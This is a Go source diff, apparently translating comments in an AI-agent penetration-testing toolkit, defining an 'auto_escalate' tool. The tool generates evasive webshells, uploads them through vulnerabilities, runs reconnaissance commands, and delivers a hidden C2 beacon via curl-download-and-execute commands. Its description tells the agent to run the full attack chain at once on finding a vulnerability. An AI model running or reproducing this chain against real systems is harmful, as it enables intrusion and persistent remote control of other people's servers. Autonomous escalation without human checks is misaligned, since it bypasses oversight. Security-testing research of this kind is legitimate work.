@@ -1,19 +1,19 @@
 package agent
 
-// tools_escalate.go — 渗透任务 ↔ 工具箱自动联动：
-//   auto_escalate：Agent 发现可利用点（上传点/命令执行/RCE）后一键调此工具
-//   自动完成：生成 payload → 部署 → 验证连接 → 升级 C2（可选）
+// tools_escalate.go — automatic pentest-task <-> toolbox linkage:
+//   auto_escalate: after the agent finds an exploitable point (upload point / command execution / RCE), call this tool once
+//   to run the whole chain: generate payload -> deploy -> verify connection -> escalate to C2 (optional)
 //
-//   场景 1：文件上传漏洞 → auto_escalate("upload", url, upload_params) → 自动上传 webshell
-//   场景 2：命令执行 → auto_escalate("rce", url, cmd_template) → webshell_exec 确认
-//   场景 3：已有 webshell → auto_escalate("shell", url, password, encoder) → C2 beacon
+//   Scenario 1: file upload vulnerability -> auto_escalate("upload", url, upload_params) -> auto-upload a webshell
+//   Scenario 2: command execution -> auto_escalate("rce", url, cmd_template) -> confirm with webshell_exec
+//   Scenario 3: existing webshell -> auto_escalate("shell", url, password, encoder) -> C2 beacon
 
 import (
-	"net/http"
-	"net/url"
 	"context"
 	"encoding/json"
 	"fmt"
+	"net/http"
+	"net/url"
 	"os"
 	"path/filepath"
 	"strings"
@@ -23,50 +23,50 @@ import (
 	actool "github.com/Autumn-27/norma/tool"
 )
 
-// EscalateHook 平台侧注入的部署执行回调（由 server 注册）。
+// EscalateHook holds the deploy/execute callbacks injected by the platform (registered by the server).
 var escalateHook struct {
 	deployPayload func(ctx context.Context, vulnType, targetURL string, params map[string]any) (string, error)
 	verifyShell   func(ctx context.Context, url, password, encoder, scriptType string) (bool, string, error)
 }
 
-// SetEscalateHooks server 启动时注入。
+// SetEscalateHooks is injected by the server at startup.
 func SetEscalateHooks(deploy func(ctx context.Context, vulnType, targetURL string, params map[string]any) (string, error),
 	verify func(ctx context.Context, url, password, encoder, scriptType string) (bool, string, error)) {
 	escalateHook.deployPayload = deploy
 	escalateHook.verifyShell = verify
 }
 
-// autoEscalateTool 自动攻击链工具。
+// autoEscalateTool is the automated attack-chain tool.
 func (t *ToolSet) autoEscalateTool() actool.CoreTool {
 	return writeTool("auto_escalate",
-		`渗透测试自动攻击链——发现可利用漏洞后一键升级拿权。
+		`Automated penetration-testing attack chain — escalate and gain access with one call once an exploitable vulnerability is found.
 
-自动完成整条攻击链：
-1. 根据漏洞类型生成对应 payload（webshell / 反弹命令）
-2. 通过漏洞自动部署 payload
-3. 验证连接（webshell test）
-4. 报告结果
+Runs the whole chain automatically:
+1. Generate the matching payload for the vulnerability type (webshell / reverse shell command)
+2. Deploy the payload through the vulnerability
+3. Verify the connection (webshell test)
+4. Report the result
 
-支持场景：
-- upload: 文件上传漏洞（自动生成 webshell 并上传）
-- rce: 命令执行漏洞（直接执行命令验证权限）
-- shell: 已有 webshell（验证连接 + 信息收集）
-- c2: 从 webshell 升级到 C2 beacon
+Supported scenarios:
+- upload: file upload vulnerability (auto-generate a webshell and upload it)
+- rce: command execution vulnerability (run a command directly to verify privileges)
+- shell: existing webshell (verify the connection + gather information)
+- c2: escalate from a webshell to a C2 beacon
 
-使用时机：当你发现文件上传点、命令注入、反序列化等可利用漏洞时，立即调用此工具自动完成攻击链，不要手动逐步操作。`,
+When to use: as soon as you find an exploitable vulnerability such as a file upload point, command injection or deserialization, call this tool to run the whole attack chain instead of doing it step by step by hand.`,
 		obj(map[string]any{
-			"vuln_type": str("漏洞类型：upload（文件上传）/ rce（命令执行）/ shell（已有 webshell）/ c2（升级 C2）"),
-			"target_url": str("目标 URL（上传点/命令执行点/webshell 地址）"),
+			"vuln_type":  str("Vulnerability type: upload (file upload) / rce (command execution) / shell (existing webshell) / c2 (escalate to C2)"),
+			"target_url": str("Target URL (upload point / command execution point / webshell address)"),
 			"params": obj(map[string]any{
-				"upload_field": str("upload 场景：文件上传表单字段名"),
-				"upload_url":   str("upload 场景：上传提交 URL"),
-				"cmd_template": str("rce 场景：命令模板（{PAYLOAD} 占位符替换为 webshell 内容）"),
-				"password":     str("shell/c2 场景：webshell 连接密码"),
-				"encoder":      str("shell/c2 场景：编码器 raw/aes/xor，默认 raw"),
-				"script_type":  str("shell/c2 场景：载荷类型 php/jsp/asp 等，默认 php"),
-				"deploy_path":  str("可选：部署后 webshell 的 URL 路径"),
+				"upload_field": str("upload scenario: the file upload form field name"),
+				"upload_url":   str("upload scenario: the upload submission URL"),
+				"cmd_template": str("rce scenario: command template ({PAYLOAD} is replaced with the webshell content)"),
+				"password":     str("shell/c2 scenario: webshell connection password"),
+				"encoder":      str("shell/c2 scenario: encoder raw/aes/xor, default raw"),
+				"script_type":  str("shell/c2 scenario: payload type php/jsp/asp etc., default php"),
+				"deploy_path":  str("Optional: URL path of the webshell after deployment"),
 			}),
-			"escalate_to_c2": str("可选：shell 场景是否升级到 C2（true/false，默认 false）"),
+			"escalate_to_c2": str("Optional: whether the shell scenario escalates to C2 (true/false, default false)"),
 		}, "vuln_type", "target_url"),
 		func(ctx context.Context, in json.RawMessage) (actool.Result, error) {
 			var a struct {
@@ -76,17 +76,17 @@ func (t *ToolSet) autoEscalateTool() actool.CoreTool {
 				EscalateToC2 bool            `json:"escalate_to_c2"`
 			}
 			if err := json.Unmarshal(in, &a); err != nil {
-				return actool.Errorf("参数解析失败: " + err.Error()), nil
+				return actool.Errorf("failed to parse parameters: " + err.Error()), nil
 			}
 			if a.VulnType == "" || a.TargetURL == "" {
-				return actool.Errorf("vuln_type 和 target_url 必填"), nil
+				return actool.Errorf("vuln_type and target_url are required"), nil
 			}
 			var params map[string]any
 			_ = json.Unmarshal(a.Params, &params)
 
 			var report strings.Builder
-			report.WriteString("═══ 自动攻击链启动 ═══\n")
-			report.WriteString(fmt.Sprintf("漏洞类型: %s\n目标: %s\n\n", a.VulnType, a.TargetURL))
+			report.WriteString("═══ Attack chain started ═══\n")
+			report.WriteString(fmt.Sprintf("Vulnerability type: %s\nTarget: %s\n\n", a.VulnType, a.TargetURL))
 
 			switch a.VulnType {
 			case "upload":
@@ -98,14 +98,14 @@ func (t *ToolSet) autoEscalateTool() actool.CoreTool {
 			case "c2":
 				return t.escalateC2(ctx, a.TargetURL, params, &report)
 			default:
-				return actool.Errorf("vuln_type 需为 upload/rce/shell/c2"), nil
+				return actool.Errorf("vuln_type must be upload/rce/shell/c2"), nil
 			}
 		})
 }
 
-// escalateUpload 文件上传场景：生成 webshell → 上传 → 验证。
+// escalateUpload handles the file upload scenario: generate a webshell -> upload -> verify.
 func (t *ToolSet) escalateUpload(ctx context.Context, targetURL string, params map[string]any, report *strings.Builder) (actool.Result, error) {
-	// 1) 生成 webshell
+	// 1) Generate the webshell
 	password := "auto_" + fmt.Sprintf("%x", os.Getpid())
 	encoder, _ := params["encoder"].(string)
 	if encoder == "" {
@@ -115,15 +115,15 @@ func (t *ToolSet) escalateUpload(ctx context.Context, targetURL string, params m
 	if scriptType == "" {
 		scriptType = "php"
 	}
-	report.WriteString("[1/4] 生成 Webshell\n")
+	report.WriteString("[1/4] Generating webshell\n")
 	code, err := webshell.GenerateShell(scriptType, encoder, password)
 	if err != nil {
-		return actool.Errorf("生成失败: " + err.Error()), nil
+		return actool.Errorf("generation failed: " + err.Error()), nil
 	}
-	report.WriteString(fmt.Sprintf("  ✅ %s/%s %d 字节 密码=%s\n", scriptType, encoder, len(code), password))
+	report.WriteString(fmt.Sprintf("  ✅ %s/%s %d bytes password=%s\n", scriptType, encoder, len(code), password))
 
-	// 2) 部署（通过上传或注入）——把 shell 三要素透传给服务端，
-	// 服务端部署成功后据此把目标写进 Webshell 管理器（密码必须是真实生成值）。
+	// 2) Deploy (via upload or injection) — pass the three shell essentials through to the server so that,
+	// once deployment succeeds, it registers the target in the Webshell manager (the password must be the real generated value).
 	if params == nil {
 		params = map[string]any{}
 	}
@@ -131,53 +131,53 @@ func (t *ToolSet) escalateUpload(ctx context.Context, targetURL string, params m
 	params["shell_password"] = password
 	params["shell_encoder"] = encoder
 	params["shell_script_type"] = scriptType
-	report.WriteString("[2/4] 部署 Payload\n")
+	report.WriteString("[2/4] Deploying payload\n")
 	if escalateHook.deployPayload == nil {
-		return actool.Errorf("部署回调未注入"), nil
+		return actool.Errorf("deploy callback not injected"), nil
 	}
 	deployResult, err := escalateHook.deployPayload(ctx, "upload", targetURL, params)
 	if err != nil {
-		report.WriteString(fmt.Sprintf("  ❌ 部署失败: %s\n", err.Error()))
-		t.recordAction("auto_escalate", "上传部署 webshell 失败", map[string]any{
+		report.WriteString(fmt.Sprintf("  ❌ deployment failed: %s\n", err.Error()))
+		t.recordAction("auto_escalate", "webshell upload/deployment failed", map[string]any{
 			"target": targetURL, "vuln_type": "upload", "result": "fail", "error": truncateStr(err.Error(), 200),
 		})
 		return actool.Text(report.String()), nil
 	}
 	report.WriteString(fmt.Sprintf("  ✅ %s\n", deployResult))
 
-	// 3) 推断 webshell URL
+	// 3) Derive the webshell URL
 	shellURL := deployResult
 	if dp, ok := params["deploy_path"].(string); ok && dp != "" {
 		shellURL = strings.TrimRight(targetURL, "/") + dp
 	}
-	report.WriteString(fmt.Sprintf("[3/4] 验证连接\n  URL: %s\n", shellURL))
+	report.WriteString(fmt.Sprintf("[3/4] Verifying connection\n  URL: %s\n", shellURL))
 
-	// 4) 验证
+	// 4) Verify
 	if escalateHook.verifyShell != nil {
 		ok, output, err := escalateHook.verifyShell(ctx, shellURL, password, encoder, scriptType)
 		if err != nil {
-			report.WriteString(fmt.Sprintf("  ❌ 验证失败: %s\n", err.Error()))
-			t.recordAction("auto_escalate", "免杀 webshell 已部署但验证失败", map[string]any{
+			report.WriteString(fmt.Sprintf("  ❌ verification failed: %s\n", err.Error()))
+			t.recordAction("auto_escalate", "evasive webshell deployed but verification failed", map[string]any{
 				"target": shellURL, "vuln_type": "upload", "result": "fail", "error": truncateStr(err.Error(), 200),
 			})
 		} else if ok {
-			report.WriteString(fmt.Sprintf("  ✅ Webshell 存活！PONG=%s\n", output))
-			t.recordAction("auto_escalate", fmt.Sprintf("上传漏洞落地免杀 webshell（%s/%s）并验证存活", scriptType, encoder), map[string]any{
+			report.WriteString(fmt.Sprintf("  ✅ Webshell is alive! PONG=%s\n", output))
+			t.recordAction("auto_escalate", fmt.Sprintf("upload vulnerability landed an evasive webshell (%s/%s) and verified it is alive", scriptType, encoder), map[string]any{
 				"target": shellURL, "vuln_type": "upload", "result": "ok",
 				"script_type": scriptType, "encoder": encoder,
 			})
-			report.WriteString("\n═══ 攻击链完成 ═══\n")
-			report.WriteString(fmt.Sprintf("Webshell URL: %s\n密码: %s\n编码: %s\n", shellURL, password, encoder))
-			report.WriteString("\n后续操作：\n")
-			report.WriteString("- webshell_exec op=exec cmd=id 执行命令\n")
-			report.WriteString("- report_finding 提交漏洞（severity=critical）\n")
-			report.WriteString("- bind_finding_evidence 绑定证据\n")
-			// 保存到目标管理
-			report.WriteString(fmt.Sprintf("\n建议保存到 Webshell 管理器：url=%s password=%s encoder=%s type=%s\n",
+			report.WriteString("\n═══ Attack chain complete ═══\n")
+			report.WriteString(fmt.Sprintf("Webshell URL: %s\nPassword: %s\nEncoder: %s\n", shellURL, password, encoder))
+			report.WriteString("\nNext steps:\n")
+			report.WriteString("- webshell_exec op=exec cmd=id to run commands\n")
+			report.WriteString("- report_finding to submit the vulnerability (severity=critical)\n")
+			report.WriteString("- bind_finding_evidence to bind evidence\n")
+			// Save to target management
+			report.WriteString(fmt.Sprintf("\nSuggested: save to the Webshell manager with url=%s password=%s encoder=%s type=%s\n",
 				shellURL, password, encoder, scriptType))
 		} else {
-			report.WriteString(fmt.Sprintf("  ❌ Webshell 无响应: %s\n", output))
-			t.recordAction("auto_escalate", "免杀 webshell 已部署但无响应", map[string]any{
+			report.WriteString(fmt.Sprintf("  ❌ Webshell not responding: %s\n", output))
+			t.recordAction("auto_escalate", "evasive webshell deployed but not responding", map[string]any{
 				"target": shellURL, "vuln_type": "upload", "result": "fail",
 			})
 		}
@@ -186,32 +186,32 @@ func (t *ToolSet) escalateUpload(ctx context.Context, targetURL string, params m
 	return actool.Text(report.String()), nil
 }
 
-// escalateRCE 命令执行场景：直接验证权限。
+// escalateRCE handles the command execution scenario: verify privileges directly.
 func (t *ToolSet) escalateRCE(ctx context.Context, targetURL string, params map[string]any, report *strings.Builder) (actool.Result, error) {
 	cmdTemplate, _ := params["cmd_template"].(string)
 	if cmdTemplate == "" {
 		cmdTemplate = "echo {PAYLOAD}"
 	}
-	report.WriteString("[1/2] 验证命令执行\n")
-	report.WriteString(fmt.Sprintf("  模板: %s\n", cmdTemplate))
+	report.WriteString("[1/2] Verifying command execution\n")
+	report.WriteString(fmt.Sprintf("  Template: %s\n", cmdTemplate))
 
-	// 简单验证：执行 id 命令
+	// Simple check: run the id command
 	testCmd := strings.ReplaceAll(cmdTemplate, "{PAYLOAD}", "id")
-	report.WriteString(fmt.Sprintf("  测试命令: %s\n", testCmd))
+	report.WriteString(fmt.Sprintf("  Test command: %s\n", testCmd))
 
-	// 这里需要通过 repeater_send 或其他方式执行——简化为提示 Agent 手动验证
-	report.WriteString("\n[2/2] 建议 Agent 后续操作：\n")
-	report.WriteString("1. 用 repeater_send 发送命令执行请求\n")
-	report.WriteString("2. 确认输出含 uid= → 命令执行确认\n")
-	report.WriteString("3. auto_escalate vuln_type=shell 部署 webshell\n")
-	t.recordAction("auto_escalate", "验证命令执行场景（模板 "+truncateStr(cmdTemplate, 60)+"）", map[string]any{
+	// This would need to go through repeater_send or another route — simplified to prompting the agent to verify manually
+	report.WriteString("\n[2/2] Suggested follow-up for the agent:\n")
+	report.WriteString("1. Use repeater_send to send the command execution request\n")
+	report.WriteString("2. Confirm the output contains uid= -> command execution confirmed\n")
+	report.WriteString("3. auto_escalate vuln_type=shell to deploy a webshell\n")
+	t.recordAction("auto_escalate", "verified command execution scenario (template "+truncateStr(cmdTemplate, 60)+")", map[string]any{
 		"target": targetURL, "vuln_type": "rce", "result": "ok",
 	})
 
 	return actool.Text(report.String()), nil
 }
 
-// escalateShell 已有 webshell 场景：验证 + 信息收集 + 可选 C2。
+// escalateShell handles the existing webshell scenario: verify + gather information + optional C2.
 func (t *ToolSet) escalateShell(ctx context.Context, targetURL string, params map[string]any, escalateC2 bool, report *strings.Builder) (actool.Result, error) {
 	password, _ := params["password"].(string)
 	encoder, _ := params["encoder"].(string)
@@ -222,7 +222,7 @@ func (t *ToolSet) escalateShell(ctx context.Context, targetURL string, params ma
 	if scriptType == "" {
 		scriptType = "php"
 	}
-	report.WriteString("[1/3] 验证 Webshell\n")
+	report.WriteString("[1/3] Verifying webshell\n")
 	if escalateHook.verifyShell != nil {
 		ok, output, err := escalateHook.verifyShell(ctx, targetURL, password, encoder, scriptType)
 		if err != nil {
@@ -230,46 +230,46 @@ func (t *ToolSet) escalateShell(ctx context.Context, targetURL string, params ma
 			return actool.Text(report.String()), nil
 		}
 		if ok {
-			report.WriteString(fmt.Sprintf("  ✅ Webshell 存活 PONG=%s\n", output))
+			report.WriteString(fmt.Sprintf("  ✅ Webshell alive PONG=%s\n", output))
 		} else {
-			report.WriteString("  ❌ Webshell 无响应\n")
+			report.WriteString("  ❌ Webshell not responding\n")
 			return actool.Text(report.String()), nil
 		}
 	}
 
-	// 信息收集
-	report.WriteString("[2/3] 快速信息收集\n")
+	// Information gathering
+	report.WriteString("[2/3] Quick information gathering\n")
 	cli := &webshell.Client{URL: targetURL, Password: password, Encoder: encoder, ScriptType: scriptType, Proxy: t.egressProxyFor(targetURL)}
 	res, err := cli.ExecCmd("id; uname -a; hostname")
 	if err == nil && res.OK {
 		report.WriteString(fmt.Sprintf("  ✅ %s\n", truncateStr(res.Output, 200)))
 	} else {
-		report.WriteString("  ⚠️ 信息收集失败\n")
+		report.WriteString("  ⚠️ information gathering failed\n")
 	}
 
-	// C2 升级
+	// C2 escalation
 	if escalateC2 {
-		report.WriteString("[3/3] 升级到 C2\n")
-		report.WriteString("  下发 beacon 命令到 webshell...\n")
+		report.WriteString("[3/3] Escalating to C2\n")
+		report.WriteString("  Delivering the beacon command to the webshell...\n")
 		beaconCmd := "curl -sL http://C2_SERVER/beacon -o /tmp/.sys && chmod +x /tmp/.sys && nohup /tmp/.sys &"
 		res, err := cli.ExecCmd(beaconCmd)
 		if err == nil && res.OK {
-			report.WriteString("  ✅ Beacon 已下发（等待回连 C2 指挥台）\n")
+			report.WriteString("  ✅ Beacon delivered (waiting for callback to the C2 console)\n")
 		} else {
-			report.WriteString("  ⚠️ Beacon 下发失败（目标机可能无 curl）\n")
+			report.WriteString("  ⚠️ Beacon delivery failed (the target may not have curl)\n")
 		}
 	} else {
-		report.WriteString("[3/3] C2 升级跳过（escalate_to_c2=false）\n")
+		report.WriteString("[3/3] C2 escalation skipped (escalate_to_c2=false)\n")
 	}
 
-	report.WriteString("\n═══ 攻击链完成 ═══\n")
-	t.recordAction("auto_escalate", "已有 webshell 验证存活"+map[bool]string{true: "并升级 C2", false: ""}[escalateC2], map[string]any{
+	report.WriteString("\n═══ Attack chain complete ═══\n")
+	t.recordAction("auto_escalate", "existing webshell verified alive"+map[bool]string{true: " and escalated to C2", false: ""}[escalateC2], map[string]any{
 		"target": targetURL, "vuln_type": "shell", "result": "ok", "encoder": encoder,
 	})
 	return actool.Text(report.String()), nil
 }
 
-// escalateC2 从 webshell 部署 C2 beacon。
+// escalateC2 deploys a C2 beacon from a webshell.
 func (t *ToolSet) escalateC2(ctx context.Context, targetURL string, params map[string]any, report *strings.Builder) (actool.Result, error) {
 	password, _ := params["password"].(string)
 	encoder, _ := params["encoder"].(string)
@@ -280,44 +280,44 @@ func (t *ToolSet) escalateC2(ctx context.Context, targetURL string, params map[s
 	if scriptType == "" {
 		scriptType = "php"
 	}
-	report.WriteString("[1/2] 验证 Webshell\n")
+	report.WriteString("[1/2] Verifying webshell\n")
 	cli := &webshell.Client{URL: targetURL, Password: password, Encoder: encoder, ScriptType: scriptType, Proxy: t.egressProxyFor(targetURL)}
 	testRes, err := cli.Test()
 	if err != nil || !testRes.OK {
-		report.WriteString("  ❌ Webshell 不可达\n")
+		report.WriteString("  ❌ Webshell unreachable\n")
 		return actool.Text(report.String()), nil
 	}
-	report.WriteString("  ✅ Webshell 存活\n")
+	report.WriteString("  ✅ Webshell alive\n")
 
-	report.WriteString("[2/2] 部署 C2 Beacon\n")
-	// 查询 C2 可用性
+	report.WriteString("[2/2] Deploying C2 beacon\n")
+	// Check C2 availability
 	cfg := c2client.FromEnv()
 	c2cli := c2client.New(cfg)
 	clients, err := c2cli.ListClients(ctx, nil)
 	if err != nil {
-		report.WriteString(fmt.Sprintf("  ❌ C2 服务器不可达: %s\n", err.Error()))
+		report.WriteString(fmt.Sprintf("  ❌ C2 server unreachable: %s\n", err.Error()))
 		return actool.Text(report.String()), nil
 	}
-	report.WriteString(fmt.Sprintf("  ✅ C2 在线（%d 个会话）\n", len(clients)))
+	report.WriteString(fmt.Sprintf("  ✅ C2 online (%d sessions)\n", len(clients)))
 
-	// 通过 webshell 下发 beacon 部署命令
-	// 实际 beacon 二进制 URL 需要配置
+	// Deliver the beacon deployment command through the webshell
+	// The actual beacon binary URL needs to be configured
 	beaconURL := "http://" + c2ServerAddress() + "/beacon"
 	deployCmd := fmt.Sprintf("curl -sL %s -o /tmp/.sysd 2>/dev/null && chmod +x /tmp/.sysd && nohup /tmp/.sysd &>/dev/null & echo BEACET-DEPLOYED", beaconURL)
 	res, err := cli.ExecCmd(deployCmd)
 	if err == nil && res.OK && strings.Contains(res.Output, "DEPLOYED") {
-		report.WriteString("  ✅ Beacon 部署命令已执行（等待回连）\n")
-		report.WriteString("\n═══ C2 升级完成 ═══\n")
-		report.WriteString("新 beacon 将出现在 C2 指挥台（工具箱 → C2 指挥）\n")
-		t.recordAction("c2_beacon", "经 webshell 部署 C2 beacon（等待回连）", map[string]any{
+		report.WriteString("  ✅ Beacon deployment command executed (waiting for callback)\n")
+		report.WriteString("\n═══ C2 escalation complete ═══\n")
+		report.WriteString("The new beacon will appear in the C2 console (Toolbox -> C2 Command)\n")
+		t.recordAction("c2_beacon", "deployed C2 beacon via webshell (waiting for callback)", map[string]any{
 			"target": targetURL, "beacon_url": beaconURL, "result": "ok",
 		})
 	} else {
-		report.WriteString("  ⚠️ 部署命令执行结果不确定\n")
+		report.WriteString("  ⚠️ deployment command result is indeterminate\n")
 		if res.Output != "" {
-			report.WriteString(fmt.Sprintf("  输出: %s\n", truncateStr(res.Output, 200)))
+			report.WriteString(fmt.Sprintf("  Output: %s\n", truncateStr(res.Output, 200)))
 		}
-		t.recordAction("c2_beacon", "C2 beacon 部署结果不确定", map[string]any{
+		t.recordAction("c2_beacon", "C2 beacon deployment result indeterminate", map[string]any{
 			"target": targetURL, "beacon_url": beaconURL, "result": "fail",
 		})
 	}
@@ -325,7 +325,7 @@ func (t *ToolSet) escalateC2(ctx context.Context, targetURL string, params map[s
 	return actool.Text(report.String()), nil
 }
 
-// c2ServerAddress 获取 C2 服务器地址。
+// c2ServerAddress returns the C2 server address.
 func c2ServerAddress() string {
 	cfg := c2client.FromEnv()
 	return strings.TrimPrefix(strings.TrimPrefix(cfg.BaseURL, "http://"), "https://")
@@ -338,48 +338,48 @@ func truncateStr(s string, n int) string {
 	return s[:n] + "..."
 }
 
-// saveWebshellTarget 保存 webshell 到目标管理（通过 server 回调）。
+// saveWebshellTarget saves a webshell to target management (through a server callback).
 func (t *ToolSet) saveWebshellTarget(url, password, encoder, scriptType string) {
-	// 通过 HTTP API 保存
+	// Save through the HTTP API
 	target := map[string]any{
 		"url": url, "password": password, "encoder": encoder,
 		"script_type": scriptType, "group": "auto", "name": "Auto " + filepath.Base(url),
 	}
-	_ = target // 实际由 server 侧的 SetEscalateHooks 处理
+	_ = target // actually handled by SetEscalateHooks on the server side
 }
 
-// fingerprintTool 指纹识别工具（Agent 可调）。
+// fingerprintTool is the fingerprinting tool (callable by the agent).
 func (t *ToolSet) fingerprintTool() actool.CoreTool {
 	return readTool("fingerprint",
-		`识别目标网站的技术栈指纹（框架/CMS/语言/容器），自动匹配 POC 库模板和知识库经验。
+		`Identify the tech-stack fingerprint of a target website (framework/CMS/language/container) and automatically match POC library templates and knowledge-base experience.
 
-三路入库：assets（资产）+ dict_entries(fingerprint)（字典，供 dict_query 复用）+ kb_summaries 检索（知识库经验）。
+Writes to three stores: assets (assets) + dict_entries(fingerprint) (a dictionary reused by dict_query) + kb_summaries search (knowledge-base experience).
 
-返回：指纹 + POC 匹配 + 知识库同类经验 + 建议后续操作。
-使用场景：渗透任务开始时先识别指纹，根据指纹+POC+知识库经验选择针对性攻击手段，减少重复侦察。`,
+Returns: fingerprint + POC matches + similar knowledge-base experience + suggested next steps.
+When to use: identify the fingerprint at the start of a pentest task, then pick targeted attack techniques based on the fingerprint + POCs + knowledge-base experience to avoid redundant reconnaissance.`,
 		obj(map[string]any{
-			"url": str("目标 URL（http://target:port/）"),
+			"url": str("Target URL (http://target:port/)"),
 		}, "url"),
 		func(ctx context.Context, in json.RawMessage) (actool.Result, error) {
 			var a struct {
 				URL string `json:"url"`
 			}
 			if err := json.Unmarshal(in, &a); err != nil || a.URL == "" {
-				return actool.Errorf("url 必填"), nil
+				return actool.Errorf("url is required"), nil
 			}
-			// 调平台 API
+			// Call the platform API
 			token := os.Getenv("FORANG_TOKEN")
 			if token == "" {
-				return actool.Errorf("平台 token 未设置（FORANG_TOKEN）"), nil
+				return actool.Errorf("platform token not set (FORANG_TOKEN)"), nil
 			}
-			req, err := http.NewRequest("GET", "http://127.0.0.1:8787/api/tools/fingerprint?url="+url.QueryEscape(a.URL), nil)
+			req, err := http.NewRequest("GET", platformAPIBase()+"/api/tools/fingerprint?url="+url.QueryEscape(a.URL), nil)
 			if err != nil {
-				return actool.Errorf("请求构造失败"), nil
+				return actool.Errorf("failed to build the request"), nil
 			}
 			req.Header.Set("Authorization", "Bearer "+token)
 			resp, err := http.DefaultClient.Do(req)
 			if err != nil {
-				return actool.Errorf("请求失败: "+err.Error()), nil
+				return actool.Errorf("request failed: " + err.Error()), nil
 			}
 			defer resp.Body.Close()
 			var result struct {
@@ -390,36 +390,36 @@ func (t *ToolSet) fingerprintTool() actool.CoreTool {
 						XPower      string `json:"x_powered_by"`
 					} `json:"fingerprint"`
 					KBExperience string `json:"kb_experience"`
-					POCMatches []struct {
+					POCMatches   []struct {
 						Name   string `json:"name"`
 						Reason string `json:"reason"`
 					} `json:"poc_matches"`
 				} `json:"data"`
 			}
 			if err := json.NewDecoder(resp.Body).Decode(&result); err != nil {
-				return actool.Errorf("解析失败"), nil
+				return actool.Errorf("failed to parse the response"), nil
 			}
 
 			var b strings.Builder
-			fmt.Fprintf(&b, "指纹: %s (Server: %s, X-Powered-By: %s)\n",
+			fmt.Fprintf(&b, "Fingerprint: %s (Server: %s, X-Powered-By: %s)\n",
 				result.Data.Fingerprint.Fingerprint, result.Data.Fingerprint.Server, result.Data.Fingerprint.XPower)
-			// 动作入图：指纹识别也留痕（含 POC 命中数，供链路复盘）。
-			t.recordAction("fingerprint", "指纹识别："+result.Data.Fingerprint.Fingerprint, map[string]any{
+			// Record the action in the graph: fingerprinting is audited too (including the POC hit count, for later chain review).
+			t.recordAction("fingerprint", "fingerprint: "+result.Data.Fingerprint.Fingerprint, map[string]any{
 				"target": a.URL, "result": "ok",
 				"fingerprint": result.Data.Fingerprint.Fingerprint,
 				"poc_matches": len(result.Data.POCMatches),
 			})
 			if len(result.Data.POCMatches) > 0 {
-				fmt.Fprintf(&b, "匹配 POC (%d 个):\n", len(result.Data.POCMatches))
+				fmt.Fprintf(&b, "Matching POCs (%d):\n", len(result.Data.POCMatches))
 				for i, m := range result.Data.POCMatches {
 					if i >= 5 {
 						break
 					}
 					fmt.Fprintf(&b, "  %d. %s — %s\n", i+1, m.Name, m.Reason)
 				}
-				b.WriteString("\n建议：用 run_poc_verify 逐个验证匹配的 POC。\n")
+				b.WriteString("\nSuggestion: verify each matching POC with run_poc_verify.\n")
 			} else {
-				b.WriteString("\n未匹配到 POC，建议手动探测常见漏洞。\n")
+				b.WriteString("\nNo POC matched; probe for common vulnerabilities manually.\n")
 			}
 			return actool.Text(b.String()), nil
 		})
